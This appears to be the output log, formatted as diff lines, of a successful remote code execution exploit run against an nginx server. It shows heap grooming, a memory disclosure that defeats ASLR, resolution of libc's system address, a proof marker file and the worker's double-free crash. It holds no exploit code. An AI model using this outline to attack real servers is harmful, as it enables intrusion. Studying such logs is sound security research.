+15:29:23 DEBUG TCP connected: endpoint=('172.26.0.2', 443) tuned=False MSS=-1 receive_window=-1
+15:29:23 DEBUG auxiliary TLS connected: cipher=TLS_AES_256_GCM_SHA384 ALPN=h2
+15:29:23 DEBUG TCP connected: endpoint=('172.26.0.2', 443) tuned=False MSS=-1 receive_window=-1
+15:29:23 DEBUG auxiliary TLS connected: cipher=TLS_AES_256_GCM_SHA384 ALPN=h2
+15:29:23 DEBUG TCP connected: endpoint=('172.26.0.2', 443) tuned=False MSS=-1 receive_window=-1
+15:29:23 DEBUG auxiliary TLS connected: cipher=TLS_AES_256_GCM_SHA384 ALPN=h2
+15:29:24 DEBUG TCP connected: endpoint=('172.26.0.2', 443) tuned=False MSS=-1 receive_window=-1
+15:29:24 DEBUG auxiliary TLS connected: cipher=TLS_AES_256_GCM_SHA384 ALPN=h2
+15:29:24 INFO auxiliary connections ready: 16
+15:29:24 INFO preparing profiled heap layout and reclaim candidates
+15:29:24 DEBUG heap streams={'warm': 991, 'b': 993, 'c': 995, 'donor': 1029, 'sink': 1037} holder_fields=2 adaptive_fields=3
+15:29:27 DEBUG gate passed: B allocation prime elapsed=0.051s frames=1 connection=open
+15:29:28 INFO profiled B/C heap layout is ready
+15:29:29 INFO heap source and overwrite target allocated; triggering copy
+15:29:31 INFO captured 14393-byte memory disclosure; resolving ASLR
+15:29:31 DEBUG disclosure capture: wire_bytes=16307 stream=1037 frame_bytes=[8192, 6201]
+15:29:31 INFO ASLR resolved: profile=golden-nginx-1.31.8-debian13-amd64 H=0x594f9ac415c0 nginx=0x594f819ad840 libc=0x72978269a000
+15:29:31 DEBUG gate passed: B free synchronization elapsed=0.051s frames=1 connection=open
+15:29:31 INFO B-free barrier observed; releasing 16 reclaim candidates
+15:29:31 INFO reclaim completed; dispatching C cleanup callback
+15:29:34 DEBUG address disclosure capture: wire_bytes=200929
+15:29:35 INFO address-directed libc symbols resolved in-band: libc=0x72978269a000 system=0x7297826ed090
+15:29:35 INFO late target-owned execution record installed; releasing final response byte
+15:29:37 INFO payload dispatched in 190.02s: H=0x594f9ac415c0 nginx=0x594f819ad840 libc=0x72978269a000 profile=golden-nginx-1.31.8-debian13-amd64 plaintext=119.02 GiB auxiliaries=16; use an external command oracle to confirm execution
+=== EXPLOIT_EXIT=0 end 2026-11-21T12:29:37.8857218-03:00 ===
+=== marker check ===
+PROVEN uid=101 gid=101 mode=644 /tmp/pwn-realrun-01
+=== nginx worker crash log ===
+
+free(): double free detected in tcache 2
+2026/11/21 15:29:37 [alert] 1#1: worker process 22 exited on signal 6
+
+
+[exited with code 0]
